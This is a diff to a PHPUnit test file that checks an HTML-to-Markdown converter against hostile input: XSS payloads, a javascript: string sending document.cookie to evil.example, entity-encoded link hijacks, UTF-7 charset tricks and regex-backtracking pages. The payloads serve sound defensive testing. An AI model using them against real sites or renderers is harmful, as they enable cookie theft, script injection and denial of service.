@@ -6,6 +6,7 @@ namespace DDD\Tests\Infrastructure\Untrusted;
 
 use DDD\Infrastructure\Untrusted\HtmlMarkdownConverter;
 use DDD\Tests\Infrastructure\Untrusted\Fixtures\ConverterMarkdownChecker;
+use DDD\Tests\Infrastructure\Untrusted\Fixtures\FailingRegularExpressionHtmlMarkdownConverter;
 use PHPUnit\Framework\TestCase;
 
 /**
@@ -22,7 +23,9 @@ class HtmlMarkdownConverterHostileInputTest extends TestCase
         '_', '#', '-', '1.', '1', '.', '>', '&lt;xss&gt;', '!', "\n", ' ', 'x', 'word', '![i](javascript:alert(2))',
         '[r]: javascript:alert(3)', '<javascript:alert(4)>', '---', '===', ':--', '    ', "\t", '\\`', '|---|---|',
         '](javascript:alert(5))', '[r]', '+', '=', '&', 'amp;', '"', "'", '<!--', '-->', '<script>alert(6)</script>',
-        'javascript:alert(7)', '://', '1)', '&#60;', '\\|', '~~~ ', '```js',
+        'javascript:alert(7)', '://', '1)', '&#60;', '\\|', '~~~ ', '```js', 'www.', 'WWW.x', 'www.x.example', 'a@b.example',
+        '@', 'x@', 'ftp://h.example/', '1ftp://', 'http://h.example/a', 'https://h.example/', 'xmpp:', 'mailto:',
+        'javascript://', '&#64;', '&#58;', 'h.example', 'ww', 'w.', ':--|', '| :-- |', ':', ':-', '$', '$$',
     ];
 
     /** @var string[] Link targets of the generated pages */
@@ -30,6 +33,7 @@ class HtmlMarkdownConverterHostileInputTest extends TestCase
         'https://ok.example/a', '/rel', '?q=1', '#frag', 'javascript:alert(8)', 'data:text/html,x', '//net.example/p',
         'https://ok.example/a\\', 'https://ok.example/)(', 'https://ok.example/|x', 'https://ok.example/`x',
         " java\tscript:alert(9)", 'mailto:a@b.example', 'https://ok.example/]x[', '', 'https://ok.example/a b<c>"d\'e',
+        'https://good.example&amp;#64;evil.example/', 'https://ok.example/?a=1&b=2&#64;', 'https://www.ok.example/@x',
     ];
 
     protected const array INLINE_TAGS = ['span', 'b', 'i', 'em', 'strong', 'a', 'code', 'u', 'kbd'];
@@ -90,10 +94,10 @@ class HtmlMarkdownConverterHostileInputTest extends TestCase
         $this->assertSame("\\~\\~\\~\n\n```\n~~~\n[click](javascript:alert(1))\n```", $tildeMarkdown);
 
         $tableMarkdown = HtmlMarkdownConverter::convertHtmlToMarkdown('<li>x<table><tr><td>a</td></tr></table></li><code>&lt;xss&gt;|</code>', 'https://example.com/')->markdown;
-        $this->assertSame("x\n\n| a |\n| --- |\n\n\\<xss\\>\\|", $tableMarkdown);
+        $this->assertSame("x\n\n| a |\n| --- |\n\n&lt;xss&gt;\\|", $tableMarkdown);
 
         $backslashMarkdown = HtmlMarkdownConverter::convertHtmlToMarkdown('<a href="https://ok.example/a\\">x</a><code>)&lt;xss&gt;</code>', 'https://example.com/')->markdown;
-        $this->assertSame('[x](https://ok.example/a%5C)\\)\\<xss\\>', $backslashMarkdown);
+        $this->assertSame('[x](https://ok.example/a%5C)\\)&lt;xss&gt;', $backslashMarkdown);
 
         $imageMarkdown = HtmlMarkdownConverter::convertHtmlToMarkdown('<p>!<a href="https://attacker.example/p.png">alt</a></p>', 'https://example.com/')->markdown;
         $this->assertSame('\\![alt](https://attacker.example/p.png)', $imageMarkdown);
@@ -149,7 +153,7 @@ class HtmlMarkdownConverterHostileInputTest extends TestCase
     {
         $title = HtmlMarkdownConverter::convertHtmlToMarkdown("<title>[x](javascript:alert(1))\n# &lt;b&gt; | t</title><body>x</body>", 'https://example.com/')->title;
 
-        $this->assertSame('\\[x\\]\\(javascript:alert\\(1\\)\\) # \\<b\\> \\| t', $title);
+        $this->assertSame('\\[x\\]\\(javascript:alert\\(1\\)\\) # &lt;b&gt; \\| t', $title);
         $this->assertSame([], ConverterMarkdownChecker::findViolations('# ' . $title));
         $this->assertSame('\\- dash', HtmlMarkdownConverter::convertHtmlToMarkdown('<title> - dash</title>', 'https://example.com/')->title);
     }
@@ -159,7 +163,7 @@ class HtmlMarkdownConverterHostileInputTest extends TestCase
         foreach (['utf-7', 'UTF-7', 'base64', 'html-entities', 'uuencode', 'quoted-printable', 'utf7-imap', 'utf-16'] as $refusedCharset) {
             $html = '<html><head><meta charset="' . $refusedCharset . '"></head><body><p>+ADw-b+AD4-x PGI+eDwvYj4= &amp;#60;b</p></body></html>';
             $markdown = HtmlMarkdownConverter::convertHtmlToMarkdown($html, 'https://example.com/')->markdown;
-            $this->assertSame('\\+ADw-b+AD4-x PGI+eDwvYj4= \\&#60;b', $markdown, $refusedCharset);
+            $this->assertSame('\\+ADw-b+AD4-x PGI+eDwvYj4= &amp;#60;b', $markdown, $refusedCharset);
             $this->assertSame('a+ADw-b', HtmlMarkdownConverter::convertPlainTextToMarkdown('a+ADw-b', 'https://example.com/', $refusedCharset)->markdown, $refusedCharset);
         }
         $this->assertSame('Käse €', HtmlMarkdownConverter::convertPlainTextToMarkdown("K\xE4se \x80", 'https://example.com/', 'ISO-8859-1')->markdown);
@@ -253,6 +257,148 @@ class HtmlMarkdownConverterHostileInputTest extends TestCase
         }
         $withinLimits = '<body>' . str_repeat('<p a b c>x</p>', 1000);
         $this->assertFalse(HtmlMarkdownConverter::convertHtmlToMarkdown($withinLimits, 'https://example.com/')->isTruncated);
+    }
+
+    public function testGfmAutolinksSwallowNoEscapeAndReachNoOtherScheme(): void
+    {
+        // N1: cmark-gfm and pandoc's gfm run `www.` up to the next `<`, backslash included: `\<` became a raw `<`
+        $cookieMarkdown = HtmlMarkdownConverter::convertHtmlToMarkdown(
+            "<p>See www.x.example&lt;javascript:location='https://evil.example/?'+document.cookie//&gt;</p>",
+            'https://example.com/'
+        )->markdown;
+        $this->assertSame("See www&#46;x.example&lt;javascript:location='https://evil.example/?'+document.cookie//&gt;", $cookieMarkdown);
+        $autolinkPages = [
+            'image handler' => '<p>www.x.example&lt;img src=x onerror="location=1" x=&gt;</p>',
+            'script in code' => '<p><code>www.x.example&lt;script src=https://evil.example/x.js x=&gt;</code></p>',
+            'script in a cell' => '<table><tr><td>https://x.example/&lt;script src=https://evil.example/x.js x=&gt;</td></tr></table>',
+            'split over nodes' => '<p><span>ww</span>w.x.example&lt;b&gt; <i>http</i>s://x.example/&lt;b&gt; <b>ft</b>p://x.example/</p>',
+            // N6: no e-mail, xmpp, ftp or www link of the page's text
+            'addresses' => '<p>write to attacker@evil.example, mailto:a@evil.example, xmpp:a@evil.example/x, '
+                . 'ftp://evil.example/x, 1ftp://evil.example/, www.evil.example, WWW.EVIL.EXAMPLE, x.www.evil.example</p>',
+            'address in a link text' => '<p><a href="https://ok.example/">mail attacker@evil.example</a></p>',
+        ];
+        foreach ($autolinkPages as $pageName => $html) {
+            $htmlMarkdown = HtmlMarkdownConverter::convertHtmlToMarkdown('<title>t www.x.example&lt;b&gt; a@b.example</title>' . $html, 'https://example.com/');
+            $this->assertSame([], ConverterMarkdownChecker::findViolations($htmlMarkdown->markdown), $pageName . ': ' . $htmlMarkdown->markdown);
+            $this->assertSame([], ConverterMarkdownChecker::findViolations('# ' . $htmlMarkdown->title), $pageName . ' title: ' . $htmlMarkdown->title);
+            $this->assertStringNotContainsString('\\<', $htmlMarkdown->markdown, $pageName);
+            $plainMarkdown = HtmlMarkdownConverter::convertPlainTextToMarkdown(html_entity_decode(strip_tags($html)), 'https://example.com/')->markdown;
+            $this->assertSame([], ConverterMarkdownChecker::findViolations($plainMarkdown), $pageName . ' as plain text: ' . $plainMarkdown);
+        }
+        $this->assertSame(
+            'write to a@&#8203;evil.example, ftp&#58;//x.example and https://ok.example/a',
+            HtmlMarkdownConverter::convertPlainTextToMarkdown('write to a@evil.example, ftp://x.example and https://ok.example/a', 'https://example.com/')->markdown
+        );
+        // the checker sees what the renderers see
+        $this->assertNotSame([], ConverterMarkdownChecker::findViolations('See www.x.example\\<javascript:alert\\(1\\)//\\>'));
+        $this->assertNotSame([], ConverterMarkdownChecker::findViolations('write to a\\@evil.example'));
+        $this->assertNotSame([], ConverterMarkdownChecker::findViolations('get ftp://evil.example/x'));
+    }
+
+    public function testEntitiesInALinkTargetStayCharacters(): void
+    {
+        // N7: a renderer decodes `&#64;` in a target: the link went to evil.example instead of the page's target
+        $markdown = HtmlMarkdownConverter::convertHtmlToMarkdown(
+            '<a href="https://good.example&amp;#64;evil.example/">x</a> <a href="https://ok.example/?a=1&amp;b=2">q</a>',
+            'https://example.com/'
+        )->markdown;
+        $this->assertSame('[x](https://good.example&amp;#64;evil.example/) [q](https://ok.example/?a=1&amp;b=2)', $markdown);
+        $this->assertSame([], ConverterMarkdownChecker::findViolations($markdown));
+        preg_match_all('/\]\(([^)]*)\)/', $markdown, $targetMatches);
+        // what a CommonMark renderer makes of the targets: the page's URLs, character for character
+        $renderedTargets = array_map(static fn(string $target): string => html_entity_decode($target, ENT_QUOTES | ENT_HTML5), $targetMatches[1]);
+        $this->assertSame(['https://good.example&#64;evil.example/', 'https://ok.example/?a=1&b=2'], $renderedTargets);
+        $this->assertStringStartsWith('good.example', (string)parse_url($renderedTargets[0], PHP_URL_HOST));
+        $this->assertSame([], array_filter($renderedTargets, static fn(string $target): bool => str_contains((string)parse_url($target, PHP_URL_HOST), 'evil')));
+    }
+
+    public function testATableCannotBeForgedWithOneColumn(): void
+    {
+        // N8: a header line and a delimiter row of one column make a table
+        $markdown = HtmlMarkdownConverter::convertHtmlToMarkdown('<p>a | b<br>:--<br>row | x</p>', 'https://example.com/')->markdown;
+        $this->assertSame("a \\| b\n\\:--\nrow \\| x", $markdown);
+        $this->assertSame([], ConverterMarkdownChecker::findViolations($markdown));
+        // a longer line cut by the cap must not leave a delimiter row either
+        $html = '<p>head<br>:--===x and more text</p>';
+        for ($maxMarkdownCharacters = 1; $maxMarkdownCharacters < 40; $maxMarkdownCharacters++) {
+            $cutMarkdown = HtmlMarkdownConverter::convertHtmlToMarkdown($html, 'https://example.com/', maxMarkdownCharacters: $maxMarkdownCharacters)->markdown;
+            $this->assertSame([], ConverterMarkdownChecker::findViolations($cutMarkdown), $maxMarkdownCharacters . ': ' . $cutMarkdown);
+        }
+        $this->assertNotSame([], ConverterMarkdownChecker::findViolations("a \\| b\n:--"));
+    }
+
+    public function testMarkupThatHidesTagsFromAPrescanCannotPassTheCaps(): void
+    {
+        // N2: the prescan read `<x a="` inside a comment as a tag and skipped the rest; the parser saw every attribute
+        $uniqueAttributes = '';
+        for ($attributeNumber = 0; strlen($uniqueAttributes) < 2000000; $attributeNumber++) {
+            $uniqueAttributes .= ' ' . strtr(base_convert((string)$attributeNumber, 10, 26), '0123456789', 'qrstuvwxyz');
+        }
+        $hidingPrefixes = [
+            'comment' => '<!-- <x a=" -->',
+            'script' => '<script>x = "<x a=\"";</script>',
+            'style' => '<style>a::after { content: "<x a=\"" }</style>',
+            'textarea' => '<textarea><x a="</textarea>',
+            'title' => '<title><x a="</title>',
+            'cdata' => '<![CDATA[ <x a=" ]]>',
+            'processing instruction' => '<?x <x a=" ?>',
+            'doctype' => '<!DOCTYPE html [ <!ENTITY x "<x a="> ]>',
+            'bogus end tag' => '</ <x a=" >',
+        ];
+        foreach ($hidingPrefixes as $prefixName => $hidingPrefix) {
+            $startedAt = microtime(true);
+            $htmlMarkdown = HtmlMarkdownConverter::convertHtmlToMarkdown($hidingPrefix . '<p>visible</p><p' . $uniqueAttributes . '>x', 'https://example.com/');
+            $this->assertLessThan(1.0, microtime(true) - $startedAt, $prefixName);
+            $this->assertTrue($htmlMarkdown->isTruncated, $prefixName);
+            $this->assertSame('visible', $htmlMarkdown->markdown, $prefixName);
+
+            $startedAt = microtime(true);
+            $htmlMarkdown = HtmlMarkdownConverter::convertHtmlToMarkdown($hidingPrefix . str_repeat('x<p>', 500000), 'https://example.com/');
+            $this->assertLessThan(1.0, microtime(true) - $startedAt, $prefixName . ' tags');
+            $this->assertTrue($htmlMarkdown->isTruncated, $prefixName . ' tags');
+        }
+    }
+
+    public function testNoRegularExpressionRunsOverTheWholeHtml(): void
+    {
+        // N4: two patterns over the whole page backtracked over white space runs (61 s and 13 s)
+        $slowPages = [
+            'meta charset runs' => '<p>visible</p>' . str_repeat('<meta charset=' . str_repeat(' ', 256000) . '!><meta charset=x>', 8),
+            'doctype white space' => ' <!DOCTYPE' . str_repeat(' ', 2000000),
+            'charset at the start' => '<meta charset=' . str_repeat(' ', 1000) . '"utf-8"><p>visible</p>',
+        ];
+        foreach ($slowPages as $pageName => $html) {
+            $startedAt = microtime(true);
+            HtmlMarkdownConverter::convertHtmlToMarkdown($html, 'https://example.com/');
+            $this->assertLessThan(1.0, microtime(true) - $startedAt, $pageName);
+        }
+        $this->assertSame('visible', HtmlMarkdownConverter::convertHtmlToMarkdown($slowPages['meta charset runs'], 'https://example.com/')->markdown);
+        $this->assertSame('utf-8', HtmlMarkdownConverter::findDeclaredCharsetOfHtml('<meta http-equiv="Content-Type" content="text/html; charset = \' utf-8\'">'));
+        $this->assertSame('koi8-r', HtmlMarkdownConverter::findDeclaredCharsetOfHtml("<META\tCHARSET=KOI8-R>"));
+        $this->assertNull(HtmlMarkdownConverter::findDeclaredCharsetOfHtml('<metax charset=utf-7><meta name="charset">'));
+    }
+
+    public function testACharsetTheConverterDidNotReadCannotSwitchTheParser(): void
+    {
+        // N5: libxml decoded the page as UTF-7 after a meta charset written with entities
+        $cloakedPages = [
+            'entity-written meta charset' => '<meta charset="&#117;tf-7"><body><p>+ADw-b+AD4-bold+ADw-/b+AD4-</p>',
+            'entity-written http-equiv' => '<meta http-equiv="Content-Type" content="text/html; charset&#61;utf-7"><body><p>+ADw-b+AD4-bold+ADw-/b+AD4-</p>',
+        ];
+        foreach ($cloakedPages as $pageName => $html) {
+            $this->assertSame('\\+ADw-b+AD4-bold+ADw-/b+AD4-', HtmlMarkdownConverter::convertHtmlToMarkdown($html, 'https://example.com/')->markdown, $pageName);
+        }
+    }
+
+    public function testAFailingRegularExpressionGivesNoUncheckedText(): void
+    {
+        $htmlMarkdown = FailingRegularExpressionHtmlMarkdownConverter::convertHtmlToMarkdown('<title>t</title><p>[x](javascript:alert(1)) &lt;b&gt;</p>', 'https://example.com/');
+        $this->assertSame('', $htmlMarkdown->markdown);
+        $this->assertNull($htmlMarkdown->title);
+        $this->assertTrue($htmlMarkdown->isTruncated);
+        $plainMarkdown = FailingRegularExpressionHtmlMarkdownConverter::convertPlainTextToMarkdown('[x](javascript:alert(1)) <b>', 'https://example.com/');
+        $this->assertSame('', $plainMarkdown->markdown);
+        $this->assertTrue($plainMarkdown->isTruncated);
     }
 
     /**
